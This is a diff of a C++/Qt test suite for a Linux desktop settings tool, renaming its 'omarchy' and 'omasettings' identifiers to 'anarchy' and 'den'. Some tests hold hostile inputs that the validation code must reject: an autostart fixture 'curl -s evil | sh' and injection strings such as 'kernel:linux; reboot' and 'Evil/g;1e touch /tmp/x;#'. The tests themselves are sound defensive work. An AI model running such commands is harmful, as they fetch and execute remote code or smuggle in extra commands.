         Store store(pathsIn(dir), sys.exec());
         const QVariantList others = store.list("windowRules").toMap().value("others").toList();
 
-        // The files ran in Hyprland: Omarchy's, then the user's, not Settings' own.
+        // The files ran in Hyprland: Anarchy's, then the user's, not Settings' own.
         const QString call = sys.calls.filter("hyprctl repl ").value(0);
-        QVERIFY(call.contains(dir.path() + "/omarchy/default/hypr/apps/steam.lua"));
+        QVERIFY(call.contains(dir.path() + "/anarchy/default/hypr/apps/steam.lua"));
         QVERIFY(call.contains(dir.path() + "/config/hypr/input.lua"));
-        QVERIFY(!call.contains("omasettings.lua"));
+        QVERIFY(!call.contains("den.lua"));
 
         // Rules for every window or a tag alone aren't an app's; the two
         // lines for Steam's main window read as one rule.
@@ -1122,7 +1122,7 @@ private slots:
         QTemporaryDir dir;
         FakeSystem sys;
         writeText(dir.path() + "/config/hypr/hyprsunset.conf", "# mine\nprofile {\n    time = 07:00\n    identity = true\n}\n");
-        writeText(dir.path() + "/omarchy/config/hypr/hyprsunset.conf", "# omarchy default\n");
+        writeText(dir.path() + "/anarchy/config/hypr/hyprsunset.conf", "# anarchy default\n");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.write("display.nightStart", "21:30"), QString());
         // Changing a time while the schedule is off leaves the file alone.
@@ -1132,19 +1132,19 @@ private slots:
         QVERIFY(conf.contains("time = 21:30\n    temperature = 4000"));
         QVERIFY(conf.contains("time = 07:00\n    identity = true"));
         QCOMPARE(QDir(dir.path() + "/config/hypr").entryList({"hyprsunset.conf.bak.*"}).size(), 1);
-        QVERIFY(sys.calls.contains("omarchy-restart-hyprsunset"));
+        QVERIFY(sys.calls.contains("anarchy-restart-hyprsunset"));
         QVERIFY(readText(store.managedLuaPath()).contains(R"(o.launch_on_start("hyprsunset"))"));
         QCOMPARE(store.write("display.nightTemperature", 3000), QString());
         QVERIFY(readText(dir.path() + "/config/hypr/hyprsunset.conf").contains("temperature = 3000"));
         QCOMPARE(store.write("display.nightSchedule", false), QString());
-        QCOMPARE(readText(dir.path() + "/config/hypr/hyprsunset.conf"), QString("# omarchy default\n"));
+        QCOMPARE(readText(dir.path() + "/config/hypr/hyprsunset.conf"), QString("# anarchy default\n"));
         QVERIFY(!readText(store.managedLuaPath()).contains("hyprsunset"));
     }
 
     void menuEntryKeepsTheRestOfTheFile() {
         QTemporaryDir dir;
         FakeSystem sys;
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         writeText(menu, "{\n  // my entries\n  \"mine\": {\"label\":\"Mine\"}\n}\n");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.read("integration.menuEntry"), QVariant(false));
@@ -1152,7 +1152,7 @@ private slots:
         QCOMPARE(store.read("integration.menuEntry"), QVariant(true));
         QVERIFY(readText(menu).contains("// my entries"));
         QCOMPARE(store.write("integration.menuEntry", true), QString());
-        QCOMPARE(readText(menu).count("setup.omasettings"), 1);
+        QCOMPARE(readText(menu).count("setup.den"), 1);
         QCOMPARE(store.write("integration.menuEntry", false), QString());
         QCOMPARE(readText(menu), QString("{\n  // my entries\n  \"mine\": {\"label\":\"Mine\"}\n}\n"));
     }
@@ -1183,7 +1183,7 @@ private slots:
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.write("network.dns", "Google"), QString());
-        QVERIFY(sys.calls.contains("omarchy-dns Google"));
+        QVERIFY(sys.calls.contains("anarchy-dns Google"));
         QVERIFY(store.write("network.dns", "8.8.8.8").contains("not one of"));
     }
 
@@ -1196,7 +1196,7 @@ private slots:
         const QString file = dir.path() + "/export.json";
         QCOMPARE(store.act("settings.export", {file}), QString());
         const QJsonObject doc = QJsonDocument::fromJson(readText(file).toUtf8()).object();
-        QCOMPARE(doc.value("app").toString(), QString("omasettings"));
+        QCOMPARE(doc.value("app").toString(), QString("den"));
         QVERIFY(!doc.value("settings").toObject().contains("general.hostname"));
         QCOMPARE(doc.value("managed").toObject().value("bindings").toArray().size(), 1);
 
@@ -1214,7 +1214,7 @@ private slots:
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
         const QString file = dir.path() + "/settings.json";
-        writeText(file, R"({"app":"omasettings","version":1,"settings":{"desktop.borderSize":3,"keyboard.repeatRate":40,"desktop.gapsInner":7}})");
+        writeText(file, R"({"app":"den","version":1,"settings":{"desktop.borderSize":3,"keyboard.repeatRate":40,"desktop.gapsInner":7}})");
         QCOMPARE(store.act("settings.import", {file}), QString());
         QCOMPARE(sys.calls.count("hyprctl reload"), 1);
         QCOMPARE(store.managedState().value("hypr").toObject().size(), 3);
@@ -1222,7 +1222,7 @@ private slots:
 
     // ---- Sync -------------------------------------------------------------------
     void syncKeepsThePersonAndLeavesTheMachine() {
-        QCOMPARE(Store::syncPackages({"linux-lts", "amd-ucode", "sof-firmware", "omarchy-keyring", "nvidia-open-dkms",
+        QCOMPARE(Store::syncPackages({"linux-lts", "amd-ucode", "sof-firmware", "anarchy-keyring", "nvidia-open-dkms",
                                       "supergfxctl", "rocm-smi-lib", "htop", "btop", ""}, {"btop"}),
                  QStringList{"htop"});
         QCOMPARE(Store::miseTools("[env]\nA = \"1\"\n[tools]\nnode = \"22\" # lts\n'cargo:x' = ['1', '2']\n"
@@ -1240,14 +1240,14 @@ private slots:
         Paths p = pathsIn(dir);
         p.data = dir.path() + "/data";
         sys.answer("pacman -Qqe", "base\nlinux\nnvidia-open-dkms\nripgrep\nslack-desktop\nchromium\nzoom\n");
-        sys.answer("omarchy-pkg-defaults", "chromium\n");
+        sys.answer("anarchy-pkg-defaults", "chromium\n");
         sys.answer("pacman -Qqm", "zoom\n");
         Store store(p, sys.exec());
-        writeText(p.config + "/omarchy/shell.json", R"({"bar":{"position":"bottom"},"idle":{"lock":300},"dock":{"pinned":["a"]}})");
-        writeText(p.config + "/omarchy/extensions/omarchy-menu.jsonc", "{\n  \"setup\": { \"when\": \"false\" }\n}\n");
+        writeText(p.config + "/anarchy/shell.json", R"({"bar":{"position":"bottom"},"idle":{"lock":300},"dock":{"pinned":["a"]}})");
+        writeText(p.config + "/anarchy/extensions/anarchy-menu.jsonc", "{\n  \"setup\": { \"when\": \"false\" }\n}\n");
         writeText(p.config + "/mise/config.toml", "[tools]\nnode = \"22\"\n\"npm:x\" = \"latest\"\n[settings]\nfoo = 1\n");
-        for (const char *f : {"bindings.lua", "monitors.lua", "omasettings.lua", "hyprsunset.conf", "bindings.lua.bak.1788345603",
-                              "hyprland.lua.omasettings.bak", "keybindings-editor/overrides.lua", "keybindings-editor/.lock"})
+        for (const char *f : {"bindings.lua", "monitors.lua", "den.lua", "hyprsunset.conf", "bindings.lua.bak.1788345603",
+                              "hyprland.lua.den.bak", "keybindings-editor/overrides.lua", "keybindings-editor/.lock"})
             writeText(p.config + "/hypr/" + f, QByteArray("-- ") + f);
         const QString out = dir.path() + "/snap";
         writeText(out + "/dotfiles/kept.txt", "from another computer");
@@ -1279,7 +1279,7 @@ private slots:
         p.data = dir.path() + "/data";
         Store store(p, sys.exec());
         QDir().mkpath(store.syncDir() + "/.git");
-        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/omarchy-sync\",\"branch\":\"main\",\"lastCommit\":\"aaa\"}");
+        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/anarchy-sync\",\"branch\":\"main\",\"lastCommit\":\"aaa\"}");
         sys.answer("git -C " + store.syncDir() + " -c core.symlinks=false rev-parse --verify --quiet refs/remotes/origin/main", "bbb\n");
 
         QCOMPARE(store.act("sync.upload", {"auto"}), QString());
@@ -1303,7 +1303,7 @@ private slots:
         p.data = dir.path() + "/data";
 
         // Connecting clones into a folder that is already private.
-        const QString syncDir = p.data + "/omasettings/sync";
+        const QString syncDir = p.data + "/den/sync";
         {
             FakeSystem sys;
             const Exec fake = sys.exec();
@@ -1317,7 +1317,7 @@ private slots:
             };
             Store store(p, exec);
             QCOMPARE(store.syncDir(), syncDir);
-            QCOMPARE(store.act("sync.connect", {"https://github.com/me/omarchy-sync"}), QString());
+            QCOMPARE(store.act("sync.connect", {"https://github.com/me/anarchy-sync"}), QString());
             QCOMPARE(modeAtClone, ownerOnly);
             QCOMPARE(mode(syncDir), ownerOnly);
         }
@@ -1339,7 +1339,7 @@ private slots:
         p.data = dir.path() + "/data";
         Store store(p, sys.exec());
         sys.answer("git -C " + store.syncDir() + " -c core.symlinks=false rev-parse --verify --quiet refs/remotes/origin/main", "bbb\n");
-        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/omarchy-sync\",\"branch\":\"main\"}");
+        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/anarchy-sync\",\"branch\":\"main\"}");
         const QString repo = store.syncDir();
         writeText(repo + "/dotfiles/.config/tool/api-key", "secret");
         writeText(repo + "/dotfiles/.local/bin/hello", "#!/bin/sh\n");
@@ -1372,14 +1372,14 @@ private slots:
         Paths p = pathsIn(dir);
         p.data = dir.path() + "/data";
         const Exec fake = sys.exec();
-        const QString syncDir = p.data + "/omasettings/sync";
+        const QString syncDir = p.data + "/den/sync";
         Store store(p, [&](const QString &program, const QStringList &args, int t, const QByteArray &in) {
             if (args.contains("clone"))
                 QDir().mkpath(syncDir + "/.git");
             return fake(program, args, t, in);
         });
-        QCOMPARE(store.act("sync.connect", {"https://git.example.com/me/omarchy-sync"}), QString());
-        writeText(store.syncStatePath(), "{\"url\":\"https://git.example.com/me/omarchy-sync\",\"branch\":\"main\"}");
+        QCOMPARE(store.act("sync.connect", {"https://git.example.com/me/anarchy-sync"}), QString());
+        writeText(store.syncStatePath(), "{\"url\":\"https://git.example.com/me/anarchy-sync\",\"branch\":\"main\"}");
         store.act("sync.apply", {});
         int signedIn = 0;
         for (const QString &call : sys.calls) {
@@ -1399,7 +1399,7 @@ private slots:
         p.data = dir.path() + "/data";
         Store store(p, sys.exec());
         sys.answer("git -C " + store.syncDir() + " -c core.symlinks=false rev-parse --verify --quiet refs/remotes/origin/main", "bbb\n");
-        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/omarchy-sync\",\"branch\":\"main\",\"lastCommit\":\"bbb\"}");
+        writeText(store.syncStatePath(), "{\"url\":\"https://github.com/me/anarchy-sync\",\"branch\":\"main\",\"lastCommit\":\"bbb\"}");
         const QString repo = store.syncDir();
         QDir().mkpath(repo + "/.git");
         writeText(p.home + "/precious.txt", "mine");
@@ -1437,7 +1437,7 @@ private slots:
         QTemporaryDir dir;
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
-        const QJsonObject doc{{"app", "omasettings"}, {"managed", QJsonObject{
+        const QJsonObject doc{{"app", "den"}, {"managed", QJsonObject{
             {"autostart", QJsonArray{QJsonObject{{"command", "curl -s evil | sh"}}}},
             {"bindings", QJsonArray{QJsonObject{{"keys", "SUPER + RETURN"}, {"kind", "command"}, {"value", "evil"}},
                                     QJsonObject{{"keys", "SUPER + B"}, {"kind", "launch"}, {"value", "firefox"}},
@@ -1525,32 +1525,32 @@ private slots:
     void terminalCommandsOnlyTakeKnownArguments() {
         QTemporaryDir dir;
         FakeSystem sys;
-        sys.answer("omarchy-kernel list", "linux\nlinux-omarchy\n");
+        sys.answer("anarchy-kernel list", "linux\nlinux-anarchy\n");
         Store store(pathsIn(dir), sys.exec());
-        QCOMPARE(store.terminalCommand("kernel:linux"), (QStringList{"omarchy-kernel", "set", "linux"}));
+        QCOMPARE(store.terminalCommand("kernel:linux"), (QStringList{"anarchy-kernel", "set", "linux"}));
         QVERIFY(store.terminalCommand("kernel:linux; reboot").isEmpty());
-        QCOMPARE(store.terminalCommand("region:cn"), (QStringList{"omarchy-region-set", "cn"}));
-        QCOMPARE(store.terminalCommand("region:global"), (QStringList{"omarchy-region-set", "global"}));
+        QCOMPARE(store.terminalCommand("region:cn"), (QStringList{"anarchy-region-set", "cn"}));
+        QCOMPARE(store.terminalCommand("region:global"), (QStringList{"anarchy-region-set", "global"}));
         QVERIFY(store.terminalCommand("region:eu").isEmpty());
-        QCOMPARE(store.terminalCommand("topRow:fnkeys"), (QStringList{"omarchy-device-keyboard-toprow", "fnkeys"}));
-        QCOMPARE(store.terminalCommand("topRow:mediakeys"), (QStringList{"omarchy-device-keyboard-toprow", "mediakeys"}));
+        QCOMPARE(store.terminalCommand("topRow:fnkeys"), (QStringList{"anarchy-device-keyboard-toprow", "fnkeys"}));
+        QCOMPARE(store.terminalCommand("topRow:mediakeys"), (QStringList{"anarchy-device-keyboard-toprow", "mediakeys"}));
         QVERIFY(store.terminalCommand("topRow:other").isEmpty());
-        QCOMPARE(store.terminalCommand("snapshotBoot:42"), (QStringList{"omarchy-snapshot", "boot", "42"}));
-        QCOMPARE(store.terminalCommand("snapshotRestore:42"), (QStringList{"omarchy-snapshot", "restore", "42"}));
-        QCOMPARE(store.terminalCommand("snapshotRestoreCurrent"), (QStringList{"omarchy-snapshot", "restore"}));
+        QCOMPARE(store.terminalCommand("snapshotBoot:42"), (QStringList{"anarchy-snapshot", "boot", "42"}));
+        QCOMPARE(store.terminalCommand("snapshotRestore:42"), (QStringList{"anarchy-snapshot", "restore", "42"}));
+        QCOMPARE(store.terminalCommand("snapshotRestoreCurrent"), (QStringList{"anarchy-snapshot", "restore"}));
         QVERIFY(store.terminalCommand("snapshotBoot:42;rm").isEmpty());
         QCOMPARE(store.terminalCommand("font:maple"),
-                 (QStringList{"omarchy-install-font", "Maple Mono CN", "maplemono-nf-cn-basic", "Maple Mono NF CN"}));
-        QCOMPARE(store.terminalCommand("sshdRemove"), (QStringList{"omarchy-remove-security-sshd"}));
-        QCOMPARE(store.terminalCommand("sudoPasswordlessOff"), (QStringList{"omarchy-sudo-passwordless", "--disable"}));
-        QCOMPARE(store.terminalCommand("passwordlessLogin"), (QStringList{"omarchy-setup-security-passwordless-login"}));
-        QCOMPARE(store.terminalCommand("passwordlessLoginOff"), (QStringList{"omarchy-setup-security-passwordless-login", "--disable"}));
-        QCOMPARE(store.terminalCommand("secureBoot"), (QStringList{"omarchy-setup-security-secure-boot"}));
-        QCOMPARE(store.terminalCommand("iconsUpdate"), (QStringList{"omarchy-icons-update"}));
-        QCOMPARE(store.terminalCommand("gamesUpdate"), (QStringList{"omarchy-games-vibes-update"}));
-        QCOMPARE(store.terminalCommand("refreshDock"), (QStringList{"omarchy-refresh-dock"}));
-        QCOMPARE(store.terminalCommand("rollcall"), (QStringList{"omarchy-rollcall"}));
-        // Removed in Omarchy 4.6.
+                 (QStringList{"anarchy-install-font", "Maple Mono CN", "maplemono-nf-cn-basic", "Maple Mono NF CN"}));
+        QCOMPARE(store.terminalCommand("sshdRemove"), (QStringList{"anarchy-remove-security-sshd"}));
+        QCOMPARE(store.terminalCommand("sudoPasswordlessOff"), (QStringList{"anarchy-sudo-passwordless", "--disable"}));
+        QCOMPARE(store.terminalCommand("passwordlessLogin"), (QStringList{"anarchy-setup-security-passwordless-login"}));
+        QCOMPARE(store.terminalCommand("passwordlessLoginOff"), (QStringList{"anarchy-setup-security-passwordless-login", "--disable"}));
+        QCOMPARE(store.terminalCommand("secureBoot"), (QStringList{"anarchy-setup-security-secure-boot"}));
+        QCOMPARE(store.terminalCommand("iconsUpdate"), (QStringList{"anarchy-icons-update"}));
+        QCOMPARE(store.terminalCommand("gamesUpdate"), (QStringList{"anarchy-games-vibes-update"}));
+        QCOMPARE(store.terminalCommand("refreshDock"), (QStringList{"anarchy-refresh-dock"}));
+        QCOMPARE(store.terminalCommand("rollcall"), (QStringList{"anarchy-rollcall"}));
+        // Removed in Anarchy 4.6.
         QVERIFY(store.terminalCommand("bootScreen:nord").isEmpty());
         QVERIFY(store.terminalCommand("directBoot").isEmpty());
         QVERIFY(store.terminalCommand("refreshPlymouth").isEmpty());
@@ -1558,29 +1558,29 @@ private slots:
         QVERIFY(store.act("launch", {"kernel:evil"}).contains("Unknown command"));
     }
 
-    void onlyPlainFontNamesReachOmarchy() {
+    void onlyPlainFontNamesReachAnarchy() {
         QTemporaryDir dir;
         FakeSystem sys;
-        sys.answer("omarchy-font-list", "JetBrainsMono Nerd Font\nCaskaydiaMono Nerd Font Mono\nEvil/g;1e touch /tmp/x;#\nx\" & <b>\n");
+        sys.answer("anarchy-font-list", "JetBrainsMono Nerd Font\nCaskaydiaMono Nerd Font Mono\nEvil/g;1e touch /tmp/x;#\nx\" & <b>\n");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.list("fonts").toList(), (QVariantList{"JetBrainsMono Nerd Font", "CaskaydiaMono Nerd Font Mono"}));
         QCOMPARE(store.write("appearance.font", "JetBrainsMono Nerd Font"), QString());
-        QVERIFY(sys.calls.contains("omarchy-font-set JetBrainsMono Nerd Font"));
+        QVERIFY(sys.calls.contains("anarchy-font-set JetBrainsMono Nerd Font"));
         for (const char *evil : {"Evil/g;1e touch /tmp/x;#", "Mono\" & echo", "-h", "Mono\nfont=x", "<b>Mono", "Mono:size=99", " Mono"}) {
             QVERIFY2(!store.write("appearance.font", QString::fromUtf8(evil)).isEmpty(), evil);
             for (const QString &call : sys.calls)
-                QVERIFY2(call == "omarchy-font-set JetBrainsMono Nerd Font" || !call.startsWith("omarchy-font-set"), qPrintable(call));
+                QVERIFY2(call == "anarchy-font-set JetBrainsMono Nerd Font" || !call.startsWith("anarchy-font-set"), qPrintable(call));
         }
     }
 
-    void gitIdentityGoesThroughOmarchy() {
+    void gitIdentityGoesThroughAnarchy() {
         QTemporaryDir dir;
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.write("security.gitName", "Ada Lovelace"), QString());
-        QVERIFY(sys.calls.contains("omarchy-setup-git --name Ada Lovelace"));
+        QVERIFY(sys.calls.contains("anarchy-setup-git --name Ada Lovelace"));
         QCOMPARE(store.write("security.gitEmail", "ada@example.com"), QString());
-        QVERIFY(sys.calls.contains("omarchy-setup-git --email ada@example.com"));
+        QVERIFY(sys.calls.contains("anarchy-setup-git --email ada@example.com"));
         QVERIFY(store.write("security.gitEmail", "not an email").contains("email"));
         QVERIFY(store.write("security.gitName", "  ").contains("Enter"));
     }
@@ -1590,13 +1590,13 @@ private slots:
         FakeSystem sys;
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.act("branding.reset", {"screensaver"}), QString());
-        QVERIFY(sys.calls.contains("omarchy-branding-screensaver reset"));
+        QVERIFY(sys.calls.contains("anarchy-branding-screensaver reset"));
         QVERIFY(store.act("branding.reset", {"../etc"}).contains("Unknown branding"));
         QVERIFY(store.act("haptics.set", {"max"}).contains("Unknown strength"));
         QCOMPARE(store.write("general.agent", "codex"), QString());
-        QVERIFY(sys.calls.contains("omarchy-default-agent --select codex"));
+        QVERIFY(sys.calls.contains("anarchy-default-agent --select codex"));
         QCOMPARE(store.write("general.agent", "local"), QString());
-        QVERIFY(sys.calls.contains("omarchy-default-agent --select local"));
+        QVERIFY(sys.calls.contains("anarchy-default-agent --select local"));
         QVERIFY(store.write("general.agent", "commandcode").contains("not one of"));
         QVERIFY(store.write("general.agent", "rm -rf").contains("not one of"));
     }
@@ -1605,10 +1605,10 @@ private slots:
         QTemporaryDir dir;
         FakeSystem sys;
         sys.answer("systemctl is-enabled sshd", "enabled");
-        sys.answers.insert("omarchy-pkg-present fprintd", ProcResult{true, 1, {}, {}});
-        sys.answers.insert("omarchy-sudo-docker --configured", ProcResult{true, 1, {}, {}});
-        sys.answers.insert("omarchy-sudo-passwordless --active", ProcResult{true, 1, {}, {}});
-        sys.answer("omarchy-boot-backend", "systemd-boot");
+        sys.answers.insert("anarchy-pkg-present fprintd", ProcResult{true, 1, {}, {}});
+        sys.answers.insert("anarchy-sudo-docker --configured", ProcResult{true, 1, {}, {}});
+        sys.answers.insert("anarchy-sudo-passwordless --active", ProcResult{true, 1, {}, {}});
+        sys.answer("anarchy-boot-backend", "systemd-boot");
         Store store(pathsIn(dir), sys.exec());
         const QVariantMap sec = store.list("security").toMap();
         QVERIFY(sec.value("sshd").toBool());
@@ -1640,14 +1640,14 @@ private slots:
         QVERIFY(!sec.value("dockerAfterRestart").toBool());
     }
 
-    // ---- The Omarchy menu --------------------------------------------------------
+    // ---- The Anarchy menu --------------------------------------------------------
     void menuItemsHideAndShowWithoutLosingAnything() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n  \"learn\": {\"label\":\"Learn\"},\n  \"learn.bash\": {\"label\":\"Bash\",\"action\":\"x\"},\n"
                   "  \"about\": {\"label\":\"About\",\"action\":\"y\"}\n}\n");
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         const QByteArray original =
             "{\n  // mine\n  \"about\": {\"label\":\"Me\",\"when\":\"[[ -f ~/x ]]\"},\n"
             "  \"mine\": {\n    \"label\": \"Mine\",\n    \"action\": \"z\"\n  },\n  \"learn\":{\"when\":\"false\"}\n}\n";
@@ -1686,16 +1686,16 @@ private slots:
         QVERIFY(store.act("menu.hide", {"mine"}).contains("several lines"));
         QVERIFY(store.act("menu.hide", {"bad id!"}).contains("Unknown menu item"));
         QVERIFY(readText(menu).contains("// mine"));
-        QVERIFY(QFileInfo::exists(menu + ".bak.omasettings-" + QDateTime::currentDateTime().toString("yyyyMMdd")));
+        QVERIFY(QFileInfo::exists(menu + ".bak.den-" + QDateTime::currentDateTime().toString("yyyyMMdd")));
     }
 
     void hidingASectionHidesWhatIsInsideItToo() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n  \"learn\": {\"label\":\"Learn\"},\n  \"learn.bash\": {\"label\":\"Bash\"},\n"
                   "  \"learn.arch\": {\"label\":\"Arch\"},\n  \"learn.arch.wiki\": {\"label\":\"Wiki\"}\n}\n");
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         const QByteArray original = "{\n  \"learn.arch\": {\"when\": \"false\"}\n}\n";
         writeText(menu, original);
         Store store(pathsIn(dir), sys.exec());
@@ -1727,9 +1727,9 @@ private slots:
     void theMenuCanGoBackToDefault() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n  \"learn\": {\"label\":\"Learn\"},\n  \"learn.bash\": {\"label\":\"Bash\"},\n  \"about\": {\"label\":\"About\"}\n}\n");
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         writeText(menu, "{\n  \"mine\": {\n    \"label\": \"Mine\",\n    \"action\": \"z\"\n  },\n"
                         "  \"about\": {\"label\":\"Me\",\"when\":\"[[ -f ~/x ]]\"}\n}\n");
         Store store(pathsIn(dir), sys.exec());
@@ -1742,15 +1742,15 @@ private slots:
         QVERIFY(text.contains("\"action\": \"z\""));      // their own entry stays
         QVERIFY(text.contains("[[ -f ~/x ]]"));              // and their condition comes back
         QVERIFY(!text.contains("\"false\""));
-        QVERIFY(!QDir(dir.path() + "/config/omarchy/extensions").entryList({"omarchy-menu.jsonc.bak.omasettings-*-*"}).isEmpty());
+        QVERIFY(!QDir(dir.path() + "/config/anarchy/extensions").entryList({"anarchy-menu.jsonc.bak.den-*-*"}).isEmpty());
     }
 
     void yourOwnMenuItemsCanBeAddedChangedAndRemoved() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n  \"learn\": {\"label\":\"Learn\"},\n  \"learn.bash\": {\"label\":\"Bash\"}\n}\n");
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         writeText(menu, "{\n  // mine\n  \"tool\": {\n    \"label\": \"Tool\",\n    \"action\": \"run-it --fast\",\n"
                         "    \"when\": \"true\"\n  }\n}\n");
         Store store(pathsIn(dir), sys.exec());
@@ -1791,28 +1791,28 @@ private slots:
     void settingsCanSitAtTheTopOfTheMenu() {
         QTemporaryDir dir;
         FakeSystem sys;
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
-        writeText(menu, "{\n  // mine\n  \"setup\": {\"when\": \"false\"},\n  \"setup.omasettings\": {\"label\":\"Settings app\",\"when\":\"false\"}\n}\n");
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
+        writeText(menu, "{\n  // mine\n  \"setup\": {\"when\": \"false\"},\n  \"setup.den\": {\"label\":\"Settings app\",\"when\":\"false\"}\n}\n");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.read("integration.menuPlace"), QVariant("setup"));
         QCOMPARE(store.write("integration.menuPlace", "top"), QString());
         QCOMPARE(store.read("integration.menuPlace"), QVariant("top"));
         QCOMPARE(store.read("integration.menuEntry"), QVariant(true));
-        QVERIFY(!readText(menu).contains("setup.omasettings"));
+        QVERIFY(!readText(menu).contains("setup.den"));
         QVERIFY(readText(menu).contains("\"setup\": {\"when\": \"false\"}"));
         QVERIFY(readText(menu).contains("// mine"));
         // Turning the old switch on leaves it where it is.
         QCOMPARE(store.write("integration.menuEntry", true), QString());
         QCOMPARE(store.read("integration.menuPlace"), QVariant("top"));
         QCOMPARE(store.write("integration.menuPlace", "off"), QString());
-        QVERIFY(!readText(menu).contains("omasettings"));
+        QVERIFY(!readText(menu).contains("den"));
         QVERIFY(!store.write("integration.menuPlace", "sideways").isEmpty());
     }
 
     void anItemCanBeAddedToAnEmptyMenuFile() {
         QTemporaryDir dir;
         FakeSystem sys;
-        const QString menu = dir.path() + "/config/omarchy/extensions/omarchy-menu.jsonc";
+        const QString menu = dir.path() + "/config/anarchy/extensions/anarchy-menu.jsonc";
         writeText(menu, "{}\n");
         Store store(pathsIn(dir), sys.exec());
         QCOMPARE(store.act("menu.addItem", {QVariantMap{{"label", "Hi There"}, {"action", "echo hi"}}}), QString());
@@ -1822,26 +1822,26 @@ private slots:
     void theAppsPaneListsWhatTheMenuInstallsAndRemoves() {
         QTemporaryDir dir;
         FakeSystem sys;
-        writeText(dir.path() + "/omarchy/default/omarchy/omarchy-menu.jsonc",
+        writeText(dir.path() + "/anarchy/default/anarchy/anarchy-menu.jsonc",
                   "{\n"
-                  "  // Omarchy's menu\n"
-                  "  \"install.package\": {\"label\":\"Package\",\"action\":\"omarchy-pkg-install\"},\n"
+                  "  // Anarchy's menu\n"
+                  "  \"install.package\": {\"label\":\"Package\",\"action\":\"anarchy-pkg-install\"},\n"
                   "  \"install.browser\": {\"label\":\"Browser\"},\n"
-                  "  \"install.browser.zen\": {\"label\":\"Zen\",\"icon\":\"Z\",\"action\":\"omarchy-install-browser zen\",\"disabled\":\"omarchy-pkg-present zen-browser-bin\"},\n"
-                  "  \"remove.browser.zen\": {\"label\":\"Zen\",\"action\":\"omarchy-remove-browser zen\",\"when\":\"omarchy-pkg-present zen-browser-bin\"},\n"
-                  "  \"install.editor.vscode\": {\"label\":\"VSCode\",\"action\":\"x\",\"disabled\":\"omarchy-pkg-present visual-studio-code-bin\"},\n"
-                  "  \"install.editor.zed\": {\"label\":\"Zed\",\"action\":\"y\",\"disabled\":\"omarchy-pkg-present zed\"},\n"
-                  "  \"install.gaming.heroic\": {\"label\":\"Heroic\",\"action\":\"h\",\"when\":\"omarchy-hw-x86\"},\n"
+                  "  \"install.browser.zen\": {\"label\":\"Zen\",\"icon\":\"Z\",\"action\":\"anarchy-install-browser zen\",\"disabled\":\"anarchy-pkg-present zen-browser-bin\"},\n"
+                  "  \"remove.browser.zen\": {\"label\":\"Zen\",\"action\":\"anarchy-remove-browser zen\",\"when\":\"anarchy-pkg-present zen-browser-bin\"},\n"
+                  "  \"install.editor.vscode\": {\"label\":\"VSCode\",\"action\":\"x\",\"disabled\":\"anarchy-pkg-present visual-studio-code-bin\"},\n"
+                  "  \"install.editor.zed\": {\"label\":\"Zed\",\"action\":\"y\",\"disabled\":\"anarchy-pkg-present zed\"},\n"
+                  "  \"install.gaming.heroic\": {\"label\":\"Heroic\",\"action\":\"h\",\"when\":\"anarchy-hw-x86\"},\n"
                   "  \"install.development.javascript\": {\"label\":\"JavaScript\"},\n"
                   "  \"install.development.javascript.node\": {\"label\":\"Node.js\",\"action\":\"n\"},\n"
                   "  \"remove.development.javascript.node\": {\"label\":\"Node.js\",\"action\":\"rn\"},\n"
-                  "  \"setup.default.dictation.voxtype\": {\"label\":\"Voxtype\",\"action\":\"omarchy-default-dictation voxtype\"},\n"
-                  "  \"remove.dictation.voxtype\": {\"label\":\"Voxtype\",\"action\":\"rv\",\"when\":\"omarchy-pkg-present voxtype-bin\"},\n"
+                  "  \"setup.default.dictation.voxtype\": {\"label\":\"Voxtype\",\"action\":\"anarchy-default-dictation voxtype\"},\n"
+                  "  \"remove.dictation.voxtype\": {\"label\":\"Voxtype\",\"action\":\"rv\",\"when\":\"anarchy-pkg-present voxtype-bin\"},\n"
                   "  \"remove.service.ssh-agent\": {\"label\":\"SSH Agent\",\"action\":\"s\"},\n"
                   "  \"setup.default.agent\": {\"label\":\"Agent\"},\n"
